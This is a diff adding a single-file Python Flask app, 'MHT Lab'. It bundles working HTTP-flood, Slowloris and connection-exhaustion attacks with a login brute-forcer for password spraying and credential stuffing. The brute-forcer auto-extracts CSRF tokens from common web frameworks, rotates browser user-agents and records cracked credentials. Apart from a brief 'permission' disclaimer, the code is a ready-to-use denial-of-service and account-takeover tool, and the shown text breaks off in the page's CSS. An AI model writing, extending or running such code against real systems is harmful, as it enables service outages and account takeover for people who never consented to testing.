@@ -1,0 +1,1304 @@
+"""
+MHT Lab - single file edition.
+
+One file. No folders, no templates, no wordlist files.
+Point it at a target you own, pick a mode, hit RUN.
+
+    pip3 install flask requests
+    python3 stresslab.py            ->  http://127.0.0.1:8080
+    PORT=9090 python3 stresslab.py  ->  http://127.0.0.1:9090
+
+Modes:  HTTP flood / Slowloris / Connection exhaustion / Mixed
+        Brute force: dictionary, password spray, credential stuffing
+        Auto CSRF token grab (Yii2, Laravel, Django, Rails, Flask-WTF)
+
+Only use it on systems you have permission to test.
+"""
+
+import base64
+import os
+import random
+import re
+import socket
+import ssl
+import threading
+import time
+from collections import Counter, deque
+from urllib.parse import urlparse, urlencode
+
+import requests
+from flask import Flask, jsonify, request, Response
+
+app = Flask(__name__)
+
+# optional shared secret — set LAB_TOKEN in the environment to require it
+LAB_TOKEN = os.environ.get("LAB_TOKEN", "").strip()
+
+
+@app.before_request
+def _token_gate():
+    if not LAB_TOKEN or not request.path.startswith("/api/"):
+        return None
+    if request.headers.get("X-Lab-Token", "") != LAB_TOKEN:
+        return jsonify({"ok": False, "error": "unauthorized"}), 401
+    return None
+
+# ---------------------------------------------------------------- favicon / logo
+FAVICON_32 = base64.b64decode(
+    "iVBORw0KGgoAAAANSUhEUgAAACAAAAAgCAMAAABEpIrGAAAAwFBMVEUyYVIfxIVPjnlekoIFYT9Ux54HFxQKIxwJNycMKyEFDQ0IRzEAAAAA14QA+JgAx3oA544At3EIZ0QFeE0Bp2cFh1UGWDoClFwV/6Ux/7EDMiMHQi0JmWItk25z/8yS/9kHIiJO/7xlkoWv/+UAGBIGGxUDJBoEJh0EKx8GLiIINSUIOCcIPCgmi2Zc/8ITXUIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAB0RpAFAAAAMHRSTlP///////////7///wA/////////////////9PT/////xH///8VKlhviilcb47///9enWHsAAABbUlEQVR42nXTiXKCMBCA4ahtskIACSGc3lpv+/5v190ACpHujDPK/5HFGWVSys298kemum0wMimvPgiaeW/sBaguBK6++OitEP5Fsk2vQztvUUl2B+72t+BwY5XoAMBAWCAq1h7AZrvdtMuP5fLx2x7Rgd1+v1+zpquiKPLaAbP1er36bsAkz8Mwc8B0tVo9t8oeENK4YPncbotiQiCivkhdQHvzEI8wWHFcUOe0OIwBYsqLoAesqO3icGEMVZzE9jfI6HZsWmPEV+SClNZG9t4gTqJoAHgHUsrYEMSJ7S3gBIIg9SlHkZ/Ecaxsf4OEnmuuqdfzT8AR0FoV2aS01sr2F+DNcwF2DRYY7gJ7aqp1KsRXXWcuUM1aozX+BE2WfQBfKeXjs2QZfXljDLyAx/uj1OCjR2AgAAYdQcmHYth5yU7C+09gEGcm6YgxQlc9ODB5hOa991Gx/9Cf91gKb3Q4dgJSnkoYmfJ8wPYHwPcthgL3iTQAAAAASUVORK5CYII="
+)
+FAVICON_180 = base64.b64decode(
+    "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"
+)
+
+
+@app.route("/favicon.ico")
+@app.route("/favicon-32.png")
+def _favicon():
+    return Response(FAVICON_32, mimetype="image/png",
+                    headers={"Cache-Control": "public, max-age=604800"})
+
+
+@app.route("/apple-touch-icon.png")
+def _touch_icon():
+    return Response(FAVICON_180, mimetype="image/png",
+                    headers={"Cache-Control": "public, max-age=604800"})
+
+
+UA_POOL = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.1 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.1 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (Linux; Android 13; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0",
+]
+
+
+# ---------------------------------------------------------------- stats
+
+class Stats:
+    """Thread-safe counters + rolling samples for the live chart."""
+
+    def __init__(self):
+        self.lock = threading.Lock()
+        self.reset()
+
+    def reset(self):
+        with self.lock:
+            self.total = 0
+            self.ok = 0
+            self.err = 0
+            self.timeout = 0
+            self.codes = Counter()
+            self.lat = deque(maxlen=4000)
+            self.samples = deque(maxlen=180)
+            self.events = deque(maxlen=80)
+            self.started = time.time()
+            self.found = []          # brute-force hits
+            self.attempts = 0
+            self.blocked = 0
+            self._last_total = 0
+            self._last_t = time.time()
+
+    def hit(self, code, latency, error=None):
+        with self.lock:
+            self.total += 1
+            self.lat.append(latency)
+            if error == "timeout":
+                self.timeout += 1
+                self.err += 1
+                self.codes["TIMEOUT"] += 1
+            elif error:
+                self.err += 1
+                self.codes["ERR"] += 1
+            else:
+                if 200 <= code < 400:
+                    self.ok += 1
+                else:
+                    self.err += 1
+                self.codes[str(code)] += 1
+
+    def event(self, text):
+        with self.lock:
+            self.events.appendleft({"t": time.strftime("%H:%M:%S"), "msg": text})
+
+    def attempt(self, user, pwd, success, note=""):
+        with self.lock:
+            self.attempts += 1
+            if success:
+                self.found.append({"user": user, "pass": pwd, "note": note})
+            if note == "blocked":
+                self.blocked += 1
+
+    def snapshot(self):
+        with self.lock:
+            now = time.time()
+            dt = now - self._last_t
+            rps = (self.total - self._last_total) / dt if dt > 0 else 0
+            self._last_t = now
+            self._last_total = self.total
+            self.samples.append(round(rps, 2))
+
+            lat = sorted(self.lat)
+            def pct(p):
+                if not lat:
+                    return 0
+                return round(lat[min(len(lat) - 1, int(len(lat) * p))] * 1000, 1)
+
+            return {
+                "total": self.total,
+                "ok": self.ok,
+                "err": self.err,
+                "timeout": self.timeout,
+                "rps": round(rps, 2),
+                "p50": pct(0.50),
+                "p95": pct(0.95),
+                "p99": pct(0.99),
+                "codes": dict(self.codes.most_common(8)),
+                "samples": list(self.samples),
+                "events": list(self.events)[:12],
+                "attempts": self.attempts,
+                "blocked": self.blocked,
+                "found": self.found[:20],
+                "uptime": round(now - self.started, 1),
+            }
+
+
+# ---------------------------------------------------------------- runner
+
+class Runner:
+    def __init__(self):
+        self.stop_evt = threading.Event()
+        self.threads = []
+        self.stats = Stats()
+        self.active = False
+        self.mode = ""
+        self.target = ""
+        self.lock = threading.Lock()
+
+    def is_active(self):
+        with self.lock:
+            return self.active
+
+    def start(self, mode, cfg):
+        with self.lock:
+            if self.active:
+                return False, "already running"
+            self.active = True
+            self.mode = mode
+            self.target = cfg.get("url", "")
+            self.stop_evt = threading.Event()
+            self.stats.reset()
+            self.threads = []
+
+        threads_n = int(cfg.get("threads", 20))
+        duration = float(cfg.get("duration", 0))
+
+        if mode == "http":
+            worker = _http_worker
+            args = (cfg,)
+        elif mode == "slowloris":
+            worker = _slowloris_worker
+            args = (cfg,)
+        elif mode == "conn":
+            worker = _conn_worker
+            args = (cfg,)
+        elif mode == "mixed":
+            worker = _mixed_worker
+            args = (cfg,)
+        elif mode == "brute":
+            # brute runs until the pair queue drains, then the run is over
+            _done = {"n": 0}
+            _done_lock = threading.Lock()
+
+            def _brute_wrap(runner, stats, stop, cfg, _n=threads_n):
+                _brute_worker(runner, stats, stop, cfg)
+                with _done_lock:
+                    _done["n"] += 1
+                    if _done["n"] >= _n:
+                        runner.stats.event("brute finished — queue drained")
+                        runner.stop()
+
+            worker = _brute_wrap
+            args = (cfg,)
+        else:
+            with self.lock:
+                self.active = False
+            return False, "unknown mode"
+
+        for i in range(threads_n):
+            t = threading.Thread(target=worker, args=(self, self.stats, self.stop_evt) + args, daemon=True)
+            t.start()
+            self.threads.append(t)
+
+        if duration > 0:
+            threading.Thread(target=self._auto_stop, args=(duration,), daemon=True).start()
+
+        self.stats.event(f"{mode} started -> {self.target} ({threads_n} threads)")
+        return True, "started"
+
+    def _auto_stop(self, duration):
+        end = time.time() + duration
+        while time.time() < end:
+            if self.stop_evt.is_set():
+                return
+            time.sleep(0.2)
+        self.stop()
+
+    def stop(self):
+        with self.lock:
+            if not self.active:
+                return False
+            self.stop_evt.set()
+            self.active = False
+        self.stats.event("stopped")
+        return True
+
+
+RUNNER = Runner()
+
+
+# ---------------------------------------------------------------- workers
+
+def _target(cfg):
+    url = cfg["url"].strip()
+    if not url.startswith(("http://", "https://")):
+        url = "https://" + url
+    return url
+
+
+def _session(cfg):
+    s = requests.Session()
+    s.headers.update({
+        "User-Agent": random.choice(UA_POOL),
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Connection": "keep-alive",
+    })
+    s.verify = bool(cfg.get("verify_tls", False))
+    return s
+
+
+def _http_worker(runner, stats, stop, cfg):
+    url = _target(cfg)
+    method = cfg.get("method", "GET").upper()
+    buster = bool(cfg.get("cache_buster", True))
+    body = cfg.get("body", "") or ""
+    timeout = float(cfg.get("timeout", 10))
+    sess = _session(cfg)
+
+    while not stop.is_set():
+        u = url
+        if buster:
+            u = url + ("&" if "?" in url else "?") + "_=" + str(random.randint(1, 10 ** 9))
+        t0 = time.time()
+        try:
+            if method == "POST":
+                r = sess.post(u, data=body, timeout=timeout, allow_redirects=False)
+            else:
+                r = sess.get(u, timeout=timeout, allow_redirects=False)
+            stats.hit(r.status_code, time.time() - t0)
+        except requests.Timeout:
+            stats.hit(0, time.time() - t0, error="timeout")
+        except Exception:
+            stats.hit(0, time.time() - t0, error="conn")
+
+
+def _slowloris_worker(runner, stats, stop, cfg):
+    """Hold many half-open requests by trickling headers."""
+    host = urlparse(_target(cfg)).hostname
+    port = urlparse(_target(cfg)).port or (443 if _target(cfg).startswith("https") else 80)
+    use_tls = _target(cfg).startswith("https")
+    keep = int(cfg.get("sockets", 8))
+    socks = []
+
+    def open_one():
+        try:
+            raw = socket.create_connection((host, port), timeout=8)
+            if use_tls:
+                ctx = ssl.create_default_context()
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                raw = ctx.wrap_socket(raw, server_hostname=host)
+            raw.sendall(f"GET /?{random.randint(1,10**9)} HTTP/1.1\r\n".encode())
+            raw.sendall(f"Host: {host}\r\n".encode())
+            raw.sendall(b"User-Agent: " + random.choice(UA_POOL).encode() + b"\r\n")
+            raw.sendall(b"Accept: */*\r\n")
+            return raw
+        except Exception:
+            return None
+
+    for _ in range(keep):
+        s = open_one()
+        if s:
+            socks.append(s)
+            stats.hit(200, 0.001)
+
+    while not stop.is_set():
+        for s in list(socks):
+            try:
+                s.sendall(b"X-a: " + str(random.randint(1, 5000)).encode() + b"\r\n")
+                stats.hit(200, 0.001)
+            except Exception:
+                try:
+                    s.close()
+                except Exception:
+                    pass
+                socks.remove(s)
+                n = open_one()
+                if n:
+                    socks.append(n)
+        time.sleep(float(cfg.get("interval", 5)))
+
+    for s in socks:
+        try:
+            s.close()
+        except Exception:
+            pass
+
+
+def _conn_worker(runner, stats, stop, cfg):
+    """Open TCP connections and sit on them."""
+    u = urlparse(_target(cfg))
+    host = u.hostname
+    port = u.port or (443 if u.scheme == "https" else 80)
+    use_tls = u.scheme == "https"
+    hold = int(cfg.get("sockets", 10))
+    socks = []
+
+    def open_one():
+        try:
+            s = socket.create_connection((host, port), timeout=8)
+            if use_tls:
+                ctx = ssl.create_default_context()
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                s = ctx.wrap_socket(s, server_hostname=host)
+            return s
+        except Exception:
+            return None
+
+    while not stop.is_set():
+        while len(socks) < hold:
+            s = open_one()
+            if s:
+                socks.append(s)
+                stats.hit(200, 0.001)
+            else:
+                stats.hit(0, 0.001, error="conn")
+                break
+        time.sleep(float(cfg.get("interval", 2)))
+
+    for s in socks:
+        try:
+            s.close()
+        except Exception:
+            pass
+
+
+def _mixed_worker(runner, stats, stop, cfg):
+    roll = random.random()
+    if roll < 0.7:
+        _http_worker(runner, stats, stop, cfg)
+    elif roll < 0.9:
+        _conn_worker(runner, stats, stop, cfg)
+    else:
+        _slowloris_worker(runner, stats, stop, cfg)
+
+
+# ---------------------------------------------------------------- brute force
+
+CSRF_PATTERNS = [
+    r'name="_csrf"\s+value="([^"]+)"',
+    r'name="csrf-token"\s+content="([^"]+)"',
+    r'name="csrfmiddlewaretoken"\s+value="([^"]+)"',
+    r'name="_token"\s+value="([^"]+)"',
+    r'name="authenticity_token"\s+value="([^"]+)"',
+]
+
+
+def _grab_csrf(sess, url, timeout=10):
+    try:
+        r = sess.get(url, timeout=timeout)
+        for pat in CSRF_PATTERNS:
+            m = re.search(pat, r.text)
+            if m:
+                return m.group(1)
+    except Exception:
+        pass
+    return None
+
+
+def _brute_worker(runner, stats, stop, cfg):
+    url = _target(cfg)
+    ufield = cfg.get("user_field", "username")
+    pfield = cfg.get("pass_field", "password")
+    success_marker = cfg.get("success_marker", "") or ""
+    fail_marker = cfg.get("fail_marker", "") or ""
+    auto_csrf = bool(cfg.get("auto_csrf", True))
+    csrf_field = cfg.get("csrf_field", "_csrf") or "_csrf"
+    delay = float(cfg.get("delay", 0))
+    timeout = float(cfg.get("timeout", 12))
+    extra = cfg.get("extra", {}) or {}
+
+    q = cfg.get("_queue")
+    while not stop.is_set():
+        try:
+            user, pwd = q.get_nowait()
+        except Exception:
+            return
+
+        sess = _session(cfg)
+        token = _grab_csrf(sess, url, timeout) if auto_csrf else None
+        data = {ufield: user, pfield: pwd}
+        data.update(extra)
+        if token:
+            data[csrf_field] = token
+
+        t0 = time.time()
+        try:
+            r = sess.post(url, data=data, timeout=timeout, allow_redirects=True)
+        except requests.Timeout:
+            stats.hit(0, time.time() - t0, error="timeout")
+            stats.attempt(user, pwd, False)
+            continue
+        except Exception:
+            stats.hit(0, time.time() - t0, error="conn")
+            stats.attempt(user, pwd, False)
+            continue
+
+        lat = time.time() - t0
+        stats.hit(r.status_code, lat)
+        body = r.text or ""
+
+        if r.status_code == 400 and "verify your data" in body.lower():
+            # token went stale, refresh once
+            token = _grab_csrf(sess, url, timeout)
+            if token:
+                data[csrf_field] = token
+                try:
+                    r = sess.post(url, data=data, timeout=timeout, allow_redirects=True)
+                    body = r.text or ""
+                    stats.hit(r.status_code, time.time() - t0)
+                except Exception:
+                    pass
+
+        success = False
+        note = ""
+        if success_marker:
+            success = success_marker in body
+        elif fail_marker:
+            success = fail_marker not in body
+        else:
+            # heuristic: a login page still showing the password field = failed
+            success = ('type="password"' not in body) and r.status_code in (200, 302)
+
+        if success:
+            stats.attempt(user, pwd, True, note="HIT")
+            stats.event(f"HIT  {user}:{pwd}")
+        else:
+            stats.attempt(user, pwd, False)
+
+        if delay:
+            time.sleep(delay)
+
+
+# ---------------------------------------------------------------- api
+
+PAGE = r"""<!DOCTYPE html>
+<html lang="my">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MHT_LAB</title>
+<link rel="icon" type="image/png" sizes="32x32" href="/favicon-32.png">
+<link rel="apple-touch-icon" href="/apple-touch-icon.png">
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0.15' y1='0' x2='0.45' y2='1'%3E%3Cstop offset='0' stop-color='%23c8fff0'/%3E%3Cstop offset='.3' stop-color='%2300ff9c'/%3E%3Cstop offset='1' stop-color='%23008a56'/%3E%3C/linearGradient%3E%3CradialGradient id='bg' cx='50%25' cy='30%25' r='75%25'%3E%3Cstop offset='0' stop-color='%2311402f'/%3E%3Cstop offset='1' stop-color='%2304080a'/%3E%3C/radialGradient%3E%3C/defs%3E%3Crect width='64' height='64' rx='14' fill='url(%23bg)'/%3E%3Crect x='1' y='1' width='62' height='62' rx='13' fill='none' stroke='%2300ff9c' stroke-width='1.4' stroke-opacity='.22'/%3E%3Cpolygon points='15,47 15,13 23.5,13 32,30.5 40.5,13 49,13 49,47 41,47 41,27.5 32,52.5 23,27.5 23,47' fill='url(%23g)'/%3E%3C/svg%3E">
+<meta name="theme-color" content="#05070a">
+<style>
+  :root{
+    --bg:#05070a; --panel:#080d11; --panel2:#0b1218; --line:#16232b;
+    --txt:#c6e8d6; --dim:#557065; --green:#00ff9c; --green2:#00b874;
+    --red:#ff3355; --amber:#ffc14d; --blue:#4da6ff;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  ::selection{background:rgba(0,255,156,.25);color:#fff}
+  html,body{height:100%}
+  body{
+    background:var(--bg); color:var(--txt);
+    font-family:ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,monospace;
+    font-size:13px; line-height:1.6; padding:0 20px 60px; min-height:100vh;
+    -webkit-font-smoothing:antialiased;
+  }
+  /* ---------- background layers ---------- */
+  #rain{position:fixed;inset:0;width:100%;height:100%;z-index:0;opacity:.22;pointer-events:none}
+  .grid{
+    position:fixed;inset:0;z-index:0;pointer-events:none;
+    background-image:linear-gradient(rgba(0,255,156,.045) 1px,transparent 1px),
+                     linear-gradient(90deg,rgba(0,255,156,.045) 1px,transparent 1px);
+    background-size:44px 44px;
+    mask-image:radial-gradient(circle at 50% 0%,#000 0%,transparent 78%);
+    -webkit-mask-image:radial-gradient(circle at 50% 0%,#000 0%,transparent 78%);
+  }
+  .scan{
+    position:fixed;inset:0;z-index:1;pointer-events:none;
+    background:repeating-linear-gradient(0deg,rgba(0,0,0,.22) 0 1px,transparent 1px 3px);
+    opacity:.5;mix-blend-mode:multiply;
+  }
+  .vignette{position:fixed;inset:0;z-index:1;pointer-events:none;
+    background:radial-gradient(ellipse at 50% 35%,transparent 38%,rgba(0,0,0,.6) 100%)}
+  .wrap{position:relative;z-index:2;max-width:1200px;margin:0 auto;padding-top:26px}
+  .topline{position:fixed;top:0;left:0;right:0;height:2px;z-index:3;
+    background:linear-gradient(90deg,transparent,rgba(0,255,156,.55),transparent)}
+
+  /* ---------- header ---------- */
+  header{display:flex;align-items:flex-start;gap:16px;flex-wrap:wrap;
+         padding-bottom:16px;border-bottom:1px solid var(--line);margin-bottom:0}
+  .logo{
+    display:flex;align-items:center;gap:10px;
+    font-size:26px;font-weight:700;letter-spacing:.06em;line-height:1.15;
+    color:var(--green);text-shadow:0 0 18px rgba(0,255,156,.45);
+    position:relative;
+  }
+  .logo .mark{width:31px;height:31px;flex:0 0 auto;
+              filter:drop-shadow(0 0 6px rgba(0,255,156,.28))}
+  .logo .word{white-space:nowrap}
+  .logo .brk{color:var(--dim);font-weight:400}
+  .logo .blink{animation:blink 1.05s step-end infinite}
+  @keyframes blink{0%,100%{opacity:1}50%{opacity:0}}
+  .sub{font-size:10.5px;color:var(--dim);letter-spacing:.16em;margin-top:3px}
+  .hdr-right{margin-left:auto;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+  .pill{
+    display:inline-flex;align-items:center;gap:7px;font-size:11px;letter-spacing:.06em;
+    border:1px solid var(--line);background:rgba(0,255,156,.03);
+    padding:5px 11px;border-radius:2px;color:var(--dim);text-transform:uppercase;
+  }
+  .live{width:7px;height:7px;background:var(--dim);border-radius:50%;display:inline-block}
+  .live.on{background:var(--green);box-shadow:0 0 9px var(--green);animation:pulse 1.15s infinite}
+  @keyframes pulse{0%,100%{opacity:1}50%{opacity:.25}}
+  #token{
+    width:190px;background:var(--panel2);border:1px solid var(--line);color:var(--green);
+    border-radius:2px;padding:5px 9px;font-size:11px;font-family:inherit;outline:none;
+  }
+  #token:focus{border-color:var(--green2);box-shadow:0 0 0 1px rgba(0,255,156,.15)}
+
+  /* ---------- terminal bar ---------- */
+  .termbar{
+    display:flex;align-items:center;gap:10px;flex-wrap:wrap;
+    background:#070b0f;
+    border:1px solid var(--line);border-top:none;padding:9px 14px;
+    font-size:12px;color:var(--dim);
+  }
+  .termbar .p{color:var(--green2)}
+  .termbar b{color:var(--txt);font-weight:400;max-width:520px;overflow:hidden;
+             text-overflow:ellipsis;white-space:nowrap;display:inline-block;vertical-align:bottom}
+  .caret{color:var(--green);animation:blink 1.05s step-end infinite}
+  .termbar .sp{margin-left:auto;color:var(--dim);font-size:11px}
+
+  /* ---------- tabs ---------- */
+  .tabs{display:flex;gap:8px;margin:20px 0 16px;position:relative}
+  .tab{
+    padding:7px 16px;border:1px solid var(--line);background:var(--panel);
+    color:var(--dim);cursor:pointer;font-size:12px;letter-spacing:.08em;
+    text-transform:uppercase;border-radius:2px;transition:.14s;user-select:none;
+  }
+  .tab:hover{color:var(--txt);border-color:var(--green2)}
+  .tab.on{color:#04120c;background:var(--green);border-color:var(--green);
+          box-shadow:0 0 16px rgba(0,255,156,.35);font-weight:700}
+
+  /* ---------- layout ---------- */
+  .grid2{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+  @media(max-width:900px){.grid2{grid-template-columns:1fr}}
+
+  .card{
+    position:relative;background:var(--panel);border:1px solid var(--line);
+    border-radius:2px;padding:20px 20px 18px;
+  }
+  .card::before,.card::after{
+    content:"";position:absolute;width:11px;height:11px;pointer-events:none;
+  }
+  .card::before{top:-1px;left:-1px;border-top:1px solid var(--green2);border-left:1px solid var(--green2)}
+  .card::after{bottom:-1px;right:-1px;border-bottom:1px solid var(--green2);border-right:1px solid var(--green2)}
+  .card h2{
+    font-size:10.5px;letter-spacing:.18em;text-transform:uppercase;
+    color:var(--green2);margin-bottom:16px;font-weight:600;
+    display:flex;align-items:center;gap:8px;
+  }
+  .card h2::after{content:"";flex:1;height:1px;background:var(--line)}
+
+  label{display:block;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;
+        color:var(--dim);margin:13px 0 5px}
+  input,select,textarea{
+    width:100%;background:var(--panel2);border:1px solid var(--line);color:var(--txt);
+    border-radius:2px;padding:8px 10px;font-size:12.5px;font-family:inherit;outline:none;
+    transition:.14s;
+  }
+  input:focus,select:focus,textarea:focus{
+    border-color:var(--green2);box-shadow:0 0 0 1px rgba(0,255,156,.14),0 0 14px rgba(0,255,156,.08)
+  }
+  input::placeholder,textarea::placeholder{color:#33473d}
+  select{appearance:none;cursor:pointer;
+    background-image:linear-gradient(45deg,transparent 50%,var(--green2) 50%),
+                     linear-gradient(135deg,var(--green2) 50%,transparent 50%);
+    background-position:calc(100% - 15px) 50%,calc(100% - 10px) 50%;
